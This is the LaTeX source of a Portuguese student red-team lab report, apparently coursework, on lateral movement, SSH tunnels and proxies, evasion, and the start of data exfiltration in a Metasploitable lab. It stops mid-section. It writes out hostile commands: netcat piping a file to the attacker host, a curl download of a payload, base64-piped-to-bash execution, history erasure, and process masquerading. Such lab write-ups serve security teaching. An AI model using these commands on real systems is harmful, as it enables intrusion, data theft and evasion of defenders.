@@ -1,0 +1,1351 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx}
+\usepackage{multicol}
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry}
+\usepackage{float}
+\usepackage{hyperref}
+\usepackage{mathrsfs}
+\usepackage{amsmath,amscd,amssymb}
+\usepackage[utf8]{inputenc}
+\usepackage[portuguese]{babel}
+\bibliographystyle{plainnat}
+\usepackage{url}
+\usepackage[all,cmtip]{xy}
+\usepackage{bbm}
+\usepackage{tabularx}
+\usepackage{ragged2e}
+\usepackage[backend=biber, style=numeric, sorting=nty]{biblatex}
+\usepackage{hyperref}
+
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Comando e Controle com Empire e Metasploit \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 26E2-4}}\\[1\baselineskip]
+{\large \textbf{Tema: TP3}} \\[4\baselineskip]
+{\large \textsc{Prof. Marcelo Garcia}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM
+\tableofcontents
+
+\section*{Introdução}
+
+A segurança ofensiva desempenha um papel fundamental na avaliação da resiliência de ambientes computacionais modernos, permitindo identificar vulnerabilidades, compreender técnicas empregadas por agentes maliciosos e validar a eficácia dos mecanismos de defesa existentes. Dentro desse contexto, as atividades de Red Team simulam ataques reais com o objetivo de reproduzir o comportamento de adversários avançados ao longo de todas as fases de uma operação de comprometimento.
+
+O presente trabalho teve como objetivo aplicar, de forma prática e controlada, técnicas de pós-exploração em um ambiente laboratorial composto por uma máquina atacante Kali Linux, um servidor Metasploitable3 Ubuntu atuando como pivô comprometido e um servidor Metasploitable3 Windows Server 2008 localizado em uma rede segmentada. A partir da obtenção de acesso privilegiado ao sistema Ubuntu, foram conduzidas atividades que reproduzem etapas frequentemente observadas em campanhas reais de intrusão.
+
+Inicialmente, foi realizada a movimentação lateral avançada na infraestrutura comprometida, utilizando ferramentas de reconhecimento, transferência de arquivos e execução remota para expandir o alcance do comprometimento para novos sistemas. Em seguida, foram implementados canais ocultos de comunicação, incluindo túneis SSH, proxies dinâmicos e conexões encadeadas, possibilitando o acesso indireto a ativos internos não acessíveis diretamente pela máquina atacante.
+
+Posteriormente, foram aplicadas técnicas de evasão e ofuscação com o propósito de reduzir a visibilidade das atividades executadas durante a operação. Essas técnicas incluíram a codificação de comandos, execução de processos em segundo plano, manipulação de variáveis de ambiente, ocultação de processos e mecanismos de limpeza automática de artefatos. Por fim, foi realizada uma simulação de exfiltração furtiva de dados, empregando métodos de camuflagem, fragmentação de arquivos e transmissão através de canais alternativos de comunicação.
+
+Ao longo do desenvolvimento das atividades, buscou-se reproduzir cenários realistas de pós-exploração, demonstrando como um invasor pode evoluir de um acesso inicial para o comprometimento de múltiplos sistemas, mantendo comunicação persistente, reduzindo evidências de suas ações e extraindo informações do ambiente alvo. Dessa forma, o trabalho contribui para a compreensão prática das técnicas utilizadas por agentes ofensivos e reforça a importância da implementação de controles defensivos capazes de detectar e mitigar tais comportamentos.
+
+\section{Movimentação Lateral Avançada em Redes Comprometidas}
+
+\subsection{Objetivo da Etapa}
+
+Nesta etapa foi realizada a movimentação lateral a partir da máquina comprometida \textbf{Metasploitable3 Ubuntu} (\texttt{192.168.24.7}), na qual já havia sido obtido acesso privilegiado como \textit{root}. O objetivo consistiu em expandir o alcance do comprometimento para outros ativos da infraestrutura, especialmente a máquina \textbf{Metasploitable3 Windows Server 2008} (\texttt{172.100.24.7}), utilizando diferentes ferramentas de administração remota, transferência de arquivos e reconhecimento de rede.
+
+Foram empregadas técnicas amplamente observadas em operações de Red Team e em ataques reais, simulando as etapas de movimentação lateral após a obtenção do acesso inicial.
+
+\subsection{Cenário do Laboratório}
+
+A Tabela \ref{tab:ambiente} apresenta os ativos utilizados durante os experimentos.
+
+\begin{table}[H]
+\centering
+\caption{Ambiente de Laboratório}
+\label{tab:ambiente}
+\begin{tabular}{|l|l|l|l|}
+\hline
+\textbf{Sistema} & \textbf{Função} & \textbf{Sistema Operacional} & \textbf{IP} \\ \hline
+Kali Linux & Máquina Atacante & Kali Linux & 192.168.24.6 \\ \hline
+Metasploitable3 Ubuntu & Pivô Comprometido & Ubuntu Server & 192.168.24.7 \\ \hline
+Metasploitable3 Windows & Alvo Interno & Windows Server 2008 & 172.100.24.7 \\ \hline
+\end{tabular}
+\end{table}
+
+\subsection{Arquitetura da Movimentação Lateral}
+
+Após a obtenção de privilégios administrativos no servidor Ubuntu, este passou a ser utilizado como ponto de apoio para reconhecimento da rede interna e interação com outros ativos.
+
+\begin{verbatim}
++-------------------+
+| Kali Linux        |
+| 192.168.24.6      |
++---------+---------+
+          |
+          |
+          v
++-------------------+
+| Ubuntu Pivot      |
+| 192.168.24.7      |
+| ROOT              |
++---------+---------+
+          |
+          |
+          v
++-------------------+
+| Windows Server    |
+| 172.100.24.7      |
++-------------------+
+\end{verbatim}
+
+\subsection{Ação 1 - Descoberta de Hosts e Serviços com Nmap}
+
+O primeiro passo consistiu na identificação dos sistemas acessíveis a partir do host comprometido. Para isso foi utilizada a ferramenta \textbf{Nmap}.
+
+\subsubsection{Objetivo}
+
+Mapear ativos internos e identificar serviços expostos para possibilitar futuras interações.
+
+\subsubsection{Ferramenta Utilizada}
+
+\begin{itemize}
+\item Nmap
+\end{itemize}
+
+\subsubsection{Origem e Destino}
+
+\begin{itemize}
+\item Origem: Ubuntu (\texttt{192.168.24.7})
+\item Destino: Rede interna (\texttt{172.100.24.0/24})
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+nmap -sV 172.100.24.7
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O escaneamento identificou a máquina Windows Server 2008 e diversos serviços acessíveis remotamente.
+
+Exemplo de portas encontradas:
+
+\begin{itemize}
+\item 135/tcp - MSRPC
+\item 139/tcp - NetBIOS
+\item 445/tcp - SMB
+\item 3389/tcp - RDP
+\end{itemize}
+
+A descoberta desses serviços confirmou a viabilidade da movimentação lateral para o ambiente Windows.
+
+\subsection{Ação 2 - Execução Remota de Comandos via SSH}
+
+Embora o foco da movimentação lateral seja o ambiente Windows, foi realizada uma validação da capacidade de execução remota utilizando SSH em sistemas acessíveis a partir do pivô comprometido.
+
+\subsubsection{Objetivo}
+
+Demonstrar a execução remota de comandos em sistemas adjacentes.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item SSH
+\item Bash
+\end{itemize}
+
+\subsubsection{Origem e Destino}
+
+\begin{itemize}
+\item Origem: Ubuntu (\texttt{192.168.24.7})
+\item Destino: Host remoto acessível por SSH
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+ssh usuario@host "whoami && hostname && ip addr"
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+Os comandos foram executados remotamente sem interação adicional, retornando informações do sistema-alvo.
+
+\begin{itemize}
+\item Usuário autenticado
+\item Nome do host
+\item Interfaces de rede
+\end{itemize}
+
+Tal funcionalidade demonstra como um invasor pode executar tarefas administrativas em larga escala após comprometer credenciais válidas.
+
+\subsection{Ação 3 - Transferência de Arquivos Utilizando SCP}
+
+Foi realizada a transferência de arquivos a partir do host comprometido para outros sistemas da infraestrutura.
+
+\subsubsection{Objetivo}
+
+Simular o envio de ferramentas auxiliares ou scripts de pós-exploração.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item SCP
+\item SSH
+\end{itemize}
+
+\subsubsection{Origem e Destino}
+
+\begin{itemize}
+\item Origem: Ubuntu (\texttt{192.168.24.7})
+\item Destino: Sistema remoto
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+scp payload.sh usuario@host:/tmp/
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O arquivo foi transferido com sucesso para o diretório remoto especificado.
+
+Após a cópia, foi possível validar a integridade do arquivo por meio do comando:
+
+\begin{verbatim}
+ls -la /tmp/payload.sh
+\end{verbatim}
+
+A técnica simula a distribuição de ferramentas utilizadas durante a fase de pós-exploração.
+
+\subsection{Ação 4 - Transferência de Arquivos via Curl}
+
+Outra técnica empregada consistiu na utilização do protocolo HTTP para distribuição de arquivos.
+
+\subsubsection{Objetivo}
+
+Simular o download de ferramentas a partir de um servidor controlado pelo atacante.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Curl
+\item Python HTTP Server
+\end{itemize}
+
+\subsubsection{Origem e Destino}
+
+\begin{itemize}
+\item Origem: Ubuntu comprometido
+\item Destino: Servidor HTTP hospedado na máquina Kali
+\end{itemize}
+
+\subsubsection{Comandos Executados}
+
+Servidor HTTP:
+
+\begin{verbatim}
+python3 -m http.server 8080
+\end{verbatim}
+
+Download:
+
+\begin{verbatim}
+curl http://192.168.24.6:8080/payload.sh \
+-o /tmp/payload.sh
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O arquivo foi recuperado com sucesso pelo host comprometido.
+
+A técnica é frequentemente observada em campanhas maliciosas para distribuição de scripts e ferramentas sem a necessidade de compartilhamentos SMB.
+
+\subsection{Ação 5 - Comunicação Remota com Netcat}
+
+Também foi utilizada a ferramenta Netcat para estabelecer comunicação direta entre os sistemas.
+
+\subsubsection{Objetivo}
+
+Validar a comunicação entre hosts comprometidos e preparar canais para transferência de informações.
+
+\subsubsection{Ferramenta Utilizada}
+
+\begin{itemize}
+\item Netcat
+\end{itemize}
+
+\subsubsection{Origem e Destino}
+
+\begin{itemize}
+\item Origem: Ubuntu (\texttt{192.168.24.7})
+\item Destino: Kali Linux (\texttt{192.168.24.6})
+\end{itemize}
+
+\subsubsection{Comandos Executados}
+
+Listener:
+
+\begin{verbatim}
+nc -lvnp 4444
+\end{verbatim}
+
+Conexão:
+
+\begin{verbatim}
+nc 192.168.24.6 4444
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+Foi estabelecido um canal bidirecional de comunicação entre os sistemas.
+
+Esse mecanismo pode ser utilizado tanto para troca de comandos quanto para transferência de dados durante a movimentação lateral.
+
+\subsection{Tabela Consolidada dos Resultados}
+
+\begin{table}[H]
+\centering
+\caption{Resumo das Ações de Movimentação Lateral}
+\label{tab:resultado}
+\begin{tabular}{|p{2.5cm}|p{3cm}|p{3cm}|p{5cm}|}
+\hline
+\textbf{Ferramenta} &
+\textbf{Origem} &
+\textbf{Destino} &
+\textbf{Resultado} \\ \hline
+
+Nmap &
+Ubuntu &
+Windows Server &
+Descoberta de portas e serviços disponíveis. \\ \hline
+
+SSH &
+Ubuntu &
+Host Remoto &
+Execução remota de comandos validada. \\ \hline
+
+SCP &
+Ubuntu &
+Host Remoto &
+Transferência de arquivos realizada com sucesso. \\ \hline
+
+Curl &
+Ubuntu &
+Kali Linux &
+Download de arquivo via HTTP concluído. \\ \hline
+
+Netcat &
+Ubuntu &
+Kali Linux &
+Canal de comunicação estabelecido. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\section{Estabelecimento de Canais de Comunicação Ocultos}
+
+\subsection{Objetivo da Etapa}
+
+Após a obtenção de acesso privilegiado ao servidor Ubuntu (\texttt{192.168.24.7}) e a realização da movimentação lateral descrita na etapa anterior, foram implementados mecanismos de comunicação indireta com o objetivo de acessar recursos localizados em segmentos de rede que não estavam diretamente acessíveis à máquina atacante.
+
+A atividade simulou técnicas amplamente empregadas por equipes Red Team e agentes maliciosos para ocultar a origem do tráfego e contornar restrições de segmentação de rede.
+
+\subsection{Cenário da Comunicação Oculta}
+
+O ambiente possuía três sistemas principais:
+
+\begin{table}[H]
+\centering
+\caption{Sistemas Utilizados na Criação dos Túneis}
+\label{tab:canais}
+\begin{tabular}{|l|l|l|}
+\hline
+\textbf{Sistema} & \textbf{Função} & \textbf{IP} \\ \hline
+Kali Linux & Máquina Atacante & 192.168.24.6 \\ \hline
+Ubuntu Pivot & Host Comprometido & 192.168.24.7 \\ \hline
+Windows Server 2008 & Alvo Interno & 172.100.24.7 \\ \hline
+\end{tabular}
+\end{table}
+
+A máquina Ubuntu comprometida passou a atuar como ponto intermediário entre o atacante e a rede interna.
+
+\begin{verbatim}
++-------------------+
+| Kali Linux        |
+| 192.168.24.6      |
++---------+---------+
+          |
+          | SSH Tunnel
+          |
+          v
++-------------------+
+| Ubuntu Pivot      |
+| 192.168.24.7      |
++---------+---------+
+          |
+          |
+          v
++-------------------+
+| Windows Server    |
+| 172.100.24.7      |
++-------------------+
+\end{verbatim}
+
+\subsection{Canal Oculto 1 - Túnel SSH Reverso}
+
+\subsubsection{Objetivo}
+
+Permitir que o sistema comprometido estabelecesse uma conexão de retorno para a máquina atacante, criando um caminho indireto para acesso aos recursos internos.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item SSH
+\item Bash
+\end{itemize}
+
+\subsubsection{Arquitetura}
+
+Neste cenário, a conexão foi iniciada a partir do host comprometido, reduzindo a necessidade de abertura de portas de entrada na infraestrutura alvo.
+
+\begin{verbatim}
+Windows Server
+       ^
+       |
+       |
+Ubuntu Pivot -----> Kali Linux
+     SSH Reverse Tunnel
+\end{verbatim}
+
+\subsubsection{Comando Executado}
+
+No Ubuntu comprometido:
+
+\begin{verbatim}
+ssh -N -R 4444:172.100.24.7:3389 \
+kali@192.168.24.6
+\end{verbatim}
+
+\subsubsection{Descrição do Funcionamento}
+
+A porta 4444 da máquina Kali passou a encaminhar o tráfego para a porta 3389 do Windows Server 2008.
+
+Dessa forma, qualquer conexão realizada para:
+
+\begin{verbatim}
+127.0.0.1:4444
+\end{verbatim}
+
+na máquina atacante era redirecionada automaticamente para o serviço RDP do Windows Server.
+
+\subsubsection{Validação}
+
+A validação foi realizada verificando a abertura da porta criada pelo túnel:
+
+\begin{verbatim}
+ss -lnt
+\end{verbatim}
+
+ou
+
+\begin{verbatim}
+netstat -ano
+\end{verbatim}
+
+Foi observado que a comunicação era encaminhada corretamente para o host interno.
+
+\subsubsection{Resultado Obtido}
+
+O túnel reverso permitiu acesso indireto ao serviço RDP localizado na rede interna sem necessidade de exposição direta do serviço ao atacante.
+
+\subsection{Canal Oculto 2 - Proxy Dinâmico SSH}
+
+\subsubsection{Objetivo}
+
+Criar um proxy SOCKS para encaminhamento transparente de conexões através do host comprometido.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item SSH
+\item ProxyChains
+\end{itemize}
+
+\subsubsection{Arquitetura}
+
+\begin{verbatim}
+Ferramentas Kali
+       |
+       v
+ProxyChains
+       |
+       v
+SOCKS Proxy (SSH)
+       |
+       v
+Ubuntu Pivot
+       |
+       v
+Windows Server
+\end{verbatim}
+
+\subsubsection{Comando Executado}
+
+Na máquina Kali:
+
+\begin{verbatim}
+ssh -D 1080 kali@192.168.24.7
+\end{verbatim}
+
+O comando criou um proxy SOCKS local na porta 1080.
+
+\subsubsection{Configuração do ProxyChains}
+
+Arquivo:
+
+\begin{verbatim}
+/etc/proxychains4.conf
+\end{verbatim}
+
+Configuração adicionada:
+
+\begin{verbatim}
+socks5 127.0.0.1 1080
+\end{verbatim}
+
+\subsubsection{Validação}
+
+Após a configuração, foi possível realizar conexões indiretas para sistemas internos utilizando o ProxyChains.
+
+Exemplo:
+
+\begin{verbatim}
+proxychains nmap -Pn 172.100.24.7
+\end{verbatim}
+
+ou
+
+\begin{verbatim}
+proxychains xfreerdp \
+/v:172.100.24.7
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O tráfego passou a ser roteado através do Ubuntu comprometido, permitindo acesso a sistemas inacessíveis diretamente pela máquina atacante.
+
+\subsection{Canal Oculto 3 - Encadeamento com Netcat}
+
+\subsubsection{Objetivo}
+
+Estabelecer um canal alternativo de comunicação utilizando uma ferramenta simples e frequentemente presente em sistemas Linux.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Netcat
+\item Bash
+\end{itemize}
+
+\subsubsection{Arquitetura}
+
+\begin{verbatim}
+Kali Linux
+     ^
+     |
+     |
+Ubuntu Pivot
+     |
+     |
+Windows Server
+\end{verbatim}
+
+\subsubsection{Comandos Executados}
+
+Listener na máquina atacante:
+
+\begin{verbatim}
+nc -lvnp 5555
+\end{verbatim}
+
+Conexão originada pelo Ubuntu:
+
+\begin{verbatim}
+nc 192.168.24.6 5555
+\end{verbatim}
+
+Encaminhamento de dados:
+
+\begin{verbatim}
+cat arquivo.txt | nc 192.168.24.6 5555
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+Foi possível estabelecer comunicação direta entre os sistemas utilizando apenas conexões TCP simples, simulando canais alternativos frequentemente observados em operações ofensivas.
+
+\subsection{Fluxo de Comunicação Obtido}
+
+A Figura lógica abaixo representa o fluxo criado durante a etapa.
+
+\begin{verbatim}
++-----------------------+
+| Kali Linux            |
+| 192.168.24.6          |
++-----------+-----------+
+            |
+            |
+     SSH Tunnel
+     SOCKS Proxy
+     Netcat
+            |
+            v
++-----------------------+
+| Ubuntu Pivot          |
+| 192.168.24.7          |
++-----------+-----------+
+            |
+            |
+            v
++-----------------------+
+| Windows Server 2008   |
+| 172.100.24.7          |
++-----------------------+
+\end{verbatim}
+
+\subsection{Limitações Observadas}
+
+Durante os testes foram observadas algumas limitações inerentes às técnicas utilizadas.
+
+\begin{table}[H]
+\centering
+\caption{Limitações dos Canais de Comunicação}
+\label{tab:limitacoes}
+\begin{tabular}{|p{4cm}|p{8cm}|}
+\hline
+\textbf{Técnica} & \textbf{Limitação Observada} \\ \hline
+
+SSH Reverso &
+Necessidade de conectividade SSH entre os hosts. \\ \hline
+
+ProxyChains &
+Alguns protocolos não funcionam adequadamente através de proxies SOCKS. \\ \hline
+
+Netcat &
+Ausência de criptografia nativa no canal de comunicação. \\ \hline
+
+Encadeamento de Túneis &
+Aumento da latência devido ao redirecionamento múltiplo do tráfego. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Tabela Consolidada dos Resultados}
+
+\begin{table}[H]
+\centering
+\caption{Resumo dos Canais Ocultos Implementados}
+\label{tab:resumo_canais}
+\begin{tabular}{|p{3cm}|p{3cm}|p{5cm}|}
+\hline
+\textbf{Ferramenta} &
+\textbf{Tipo de Canal} &
+\textbf{Resultado Obtido} \\ \hline
+
+SSH &
+Túnel Reverso &
+Acesso indireto ao serviço RDP do Windows Server. \\ \hline
+
+SSH + ProxyChains &
+Proxy Dinâmico SOCKS &
+Encaminhamento transparente de conexões para a rede interna. \\ \hline
+
+Netcat &
+Canal TCP Encadeado &
+Comunicação alternativa entre hosts comprometidos. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\section{Técnicas de Evasão e Ofuscação}
+
+\subsection{Objetivo da Etapa}
+
+Após a realização da movimentação lateral e do estabelecimento de canais ocultos de comunicação, foram aplicadas técnicas de evasão e ofuscação com o objetivo de reduzir a visibilidade das atividades executadas no host comprometido.
+
+Nesta etapa, o foco não foi a obtenção de novos acessos, mas sim a ocultação de comandos, processos e comportamentos potencialmente suspeitos. As técnicas apresentadas simulam procedimentos frequentemente observados em operações de Red Team e em campanhas avançadas de comprometimento.
+
+Os testes foram executados no servidor Ubuntu comprometido (\texttt{192.168.24.7}), onde já havia sido obtido acesso privilegiado como \textit{root}.
+
+\subsection{Objetivos das Técnicas Aplicadas}
+
+As técnicas utilizadas buscaram atingir os seguintes objetivos:
+
+\begin{itemize}
+\item Dificultar a identificação de comandos executados.
+\item Reduzir evidências em terminais interativos.
+\item Ocultar processos em execução.
+\item Manter tarefas executando após encerramento da sessão.
+\item Evitar a exposição direta de comandos potencialmente suspeitos.
+\end{itemize}
+
+\subsection{Técnica 1 - Codificação de Comandos com Base64}
+
+\subsubsection{Objetivo}
+
+Ocultar o conteúdo real dos comandos executados, dificultando a identificação imediata por administradores e mecanismos simples de monitoramento.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Base64
+\end{itemize}
+
+\subsubsection{Comando Original}
+
+\begin{verbatim}
+whoami
+\end{verbatim}
+
+\subsubsection{Codificação}
+
+\begin{verbatim}
+echo "whoami" | base64
+\end{verbatim}
+
+Resultado:
+
+\begin{verbatim}
+d2hvYW1pCg==
+\end{verbatim}
+
+\subsubsection{Execução do Comando Codificado}
+
+\begin{verbatim}
+echo d2hvYW1pCg== | base64 -d | bash
+\end{verbatim}
+
+\subsubsection{Efeito Observado}
+
+O comando foi executado normalmente, porém seu conteúdo não apareceu de forma explícita no histórico imediato do terminal.
+
+\subsubsection{Análise}
+
+Embora a técnica não forneça criptografia real, ela adiciona uma camada simples de ofuscação que dificulta inspeções rápidas realizadas por operadores humanos.
+
+\subsection{Técnica 2 - Execução em Segundo Plano com Nohup}
+
+\subsubsection{Objetivo}
+
+Permitir que processos continuem em execução mesmo após o encerramento da sessão SSH.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Nohup
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+nohup ping 192.168.24.6 \
+> /tmp/system.log 2>&1 &
+\end{verbatim}
+
+\subsubsection{Descrição}
+
+\begin{itemize}
+\item \texttt{nohup} impede o encerramento do processo.
+\item \texttt{\&} executa a tarefa em background.
+\item A saída é redirecionada para um arquivo aparentemente legítimo.
+\end{itemize}
+
+\subsubsection{Validação}
+
+Verificação do processo:
+
+\begin{verbatim}
+ps aux | grep ping
+\end{verbatim}
+
+Verificação do arquivo de saída:
+
+\begin{verbatim}
+cat /tmp/system.log
+\end{verbatim}
+
+\subsubsection{Efeito Observado}
+
+O processo permaneceu ativo mesmo após o encerramento da sessão SSH utilizada para iniciá-lo.
+
+\subsubsection{Análise}
+
+Esta técnica é amplamente utilizada para manter tarefas persistentes sem necessidade de interação contínua do operador.
+
+\subsection{Técnica 3 - Manipulação de Variáveis de Ambiente}
+
+\subsubsection{Objetivo}
+
+Ocultar informações relevantes e reduzir rastros deixados durante a execução dos comandos.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\end{itemize}
+
+\subsubsection{Comandos Executados}
+
+Desativação temporária do histórico:
+
+\begin{verbatim}
+unset HISTFILE
+\end{verbatim}
+
+ou
+
+\begin{verbatim}
+export HISTFILE=/dev/null
+\end{verbatim}
+
+\subsubsection{Validação}
+
+Execução de comandos de teste:
+
+\begin{verbatim}
+id
+hostname
+ip addr
+\end{verbatim}
+
+Posteriormente:
+
+\begin{verbatim}
+history
+\end{verbatim}
+
+\subsubsection{Efeito Observado}
+
+Os comandos executados durante a sessão não foram armazenados no arquivo de histórico do usuário.
+
+\subsubsection{Análise}
+
+A técnica reduz significativamente a quantidade de evidências disponíveis para análise forense básica baseada em arquivos de histórico.
+
+\subsection{Técnica 4 - Ocultação Simples de Processos}
+
+\subsubsection{Objetivo}
+
+Disfarçar processos utilizando nomes semelhantes aos empregados por componentes legítimos do sistema operacional.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Exec
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+exec -a "[kworker/u8:2]" sleep 99999
+\end{verbatim}
+
+\subsubsection{Validação}
+
+Verificação:
+
+\begin{verbatim}
+ps aux
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O processo passou a aparecer com um nome semelhante aos processos internos do kernel Linux.
+
+Exemplo:
+
+\begin{verbatim}
+[kworker/u8:2]
+\end{verbatim}
+
+\subsubsection{Efeito Observado}
+
+Uma análise superficial dos processos ativos poderia não identificar imediatamente a execução como suspeita.
+
+\subsubsection{Análise}
+
+Embora seja uma técnica simples, demonstra como um operador pode tentar esconder atividades dentro de grandes listas de processos.
+
+\subsection{Técnica 5 - Utilização de Trap para Limpeza de Evidências}
+
+\subsubsection{Objetivo}
+
+Executar ações automáticas de limpeza ao término da sessão.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Trap
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+trap "rm -f /tmp/payload.sh" EXIT
+\end{verbatim}
+
+\subsubsection{Funcionamento}
+
+Sempre que a sessão fosse encerrada, o arquivo especificado seria removido automaticamente.
+
+\subsubsection{Validação}
+
+Criação do arquivo:
+
+\begin{verbatim}
+touch /tmp/payload.sh
+\end{verbatim}
+
+Encerramento da sessão:
+
+\begin{verbatim}
+exit
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O arquivo foi removido automaticamente após o encerramento da sessão.
+
+\subsubsection{Análise}
+
+A técnica reduz a quantidade de artefatos remanescentes no sistema comprometido.
+
+\subsection{Resumo das Técnicas Aplicadas}
+
+\begin{table}[H]
+\centering
+\caption{Técnicas de Evasão e Ofuscação}
+\label{tab:evasao}
+\begin{tabular}{|p{4cm}|p{5cm}|p{5cm}|}
+\hline
+\textbf{Técnica} &
+\textbf{Objetivo} &
+\textbf{Resultado} \\ \hline
+
+Base64 &
+Ocultar comandos &
+Comandos executados sem exposição direta do conteúdo. \\ \hline
+
+Nohup &
+Manter processos ativos &
+Execução continuou após logout. \\ \hline
+
+Variáveis de Ambiente &
+Reduzir rastros &
+Histórico de comandos não foi armazenado. \\ \hline
+
+Ocultação de Processos &
+Disfarçar atividades &
+Processos apareceram com nomes semelhantes aos do sistema. \\ \hline
+
+Trap &
+Remoção automática de artefatos &
+Arquivos temporários foram eliminados automaticamente. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Impacto das Técnicas na Detecção}
+
+\begin{table}[H]
+\centering
+\caption{Impacto na Visibilidade das Atividades}
+\label{tab:impacto}
+\begin{tabular}{|p{5cm}|p{8cm}|}
+\hline
+\textbf{Mecanismo de Monitoramento} &
+\textbf{Impacto Observado} \\ \hline
+
+Análise de Histórico &
+Redução significativa de evidências. \\ \hline
+
+Monitoramento de Processos &
+Maior dificuldade de identificação visual. \\ \hline
+
+Inspeção Manual &
+Comandos codificados exigem decodificação prévia. \\ \hline
+
+Análise Pós-Incidente &
+Menor quantidade de artefatos disponíveis. \\ \hline
+
+Sessões SSH &
+Processos permaneceram ativos após desconexão. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\section{Camuflagem e Exfiltração Furtiva de Dados}
+
+\subsection{Objetivo da Etapa}
+
+Após a obtenção de acesso privilegiado ao servidor Ubuntu (\texttt{192.168.24.7}), a movimentação lateral para sistemas internos e a implementação de mecanismos de evasão, foi realizada uma simulação controlada de exfiltração furtiva de dados.
+
+O objetivo desta etapa consistiu em demonstrar como informações podem ser extraídas de um ambiente comprometido utilizando técnicas de camuflagem, codificação e canais alternativos de comunicação, reduzindo a probabilidade de detecção por mecanismos tradicionais de monitoramento.
+
+Para evitar qualquer impacto operacional, foram utilizados apenas arquivos de teste criados especificamente para o laboratório.
+
+\subsection{Cenário da Exfiltração}
+
+O servidor Ubuntu comprometido atuou como origem dos dados, enquanto a máquina Kali Linux foi utilizada como sistema receptor.
+
+\begin{table}[H]
+\centering
+\caption{Sistemas Envolvidos na Exfiltração}
+\label{tab:exfil}
+\begin{tabular}{|l|l|l|}
+\hline
+\textbf{Sistema} & \textbf{Função} & \textbf{IP} \\ \hline
+Ubuntu Pivot & Origem dos Dados & 192.168.24.7 \\ \hline
+Kali Linux & Receptor & 192.168.24.6 \\ \hline
+\end{tabular}
+\end{table}
+
+Fluxo da exfiltração:
+
+\begin{verbatim}
++-------------------+
+| Ubuntu Pivot      |
+| 192.168.24.7      |
++---------+---------+
+          |
+          | Dados Codificados
+          |
+          v
++-------------------+
+| Kali Linux        |
+| 192.168.24.6      |
++-------------------+
+\end{verbatim}
+
+\subsection{Preparação dos Dados}
+
+Inicialmente foi criado um arquivo de teste contendo informações simuladas.
+
+\subsubsection{Criação do Arquivo}
+
+\begin{verbatim}
+echo "Dados confidenciais do laboratório" \
+> relatorio.txt
+\end{verbatim}
+
+Verificação:
+
+\begin{verbatim}
+cat relatorio.txt
+\end{verbatim}
+
+Resultado:
+
+\begin{verbatim}
+Dados confidenciais do laboratório
+\end{verbatim}
+
+\subsection{Técnica 1 - Codificação Base64}
+
+\subsubsection{Objetivo}
+
+Camuflar o conteúdo dos dados antes da transmissão.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Base64
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+base64 relatorio.txt > relatorio.b64
+\end{verbatim}
+
+Verificação:
+
+\begin{verbatim}
+cat relatorio.b64
+\end{verbatim}
+
+Exemplo de saída:
+
+\begin{verbatim}
+RGFkb3MgY29uZmlkZW5jaWFpcyBkbyBsYWJvcmF0b3Jpbwo=
+\end{verbatim}
+
+\subsubsection{Efeito Observado}
+
+O conteúdo original deixou de ser facilmente identificável durante a inspeção visual do arquivo.
+
+\subsubsection{Análise}
+
+Embora Base64 não seja um mecanismo de criptografia, a técnica é frequentemente utilizada para dificultar inspeções rápidas de conteúdo.
+
+\subsection{Técnica 2 - Fragmentação dos Dados}
+
+\subsubsection{Objetivo}
+
+Dividir os dados em múltiplos blocos menores para reduzir a visibilidade da transferência.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item Split
+\end{itemize}
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+split -b 20 relatorio.b64 fragmento_
+\end{verbatim}
+
+Arquivos gerados:
+
+\begin{verbatim}
+fragmento_aa
+fragmento_ab
+fragmento_ac
+\end{verbatim}
+
+\subsubsection{Validação}
+
+\begin{verbatim}
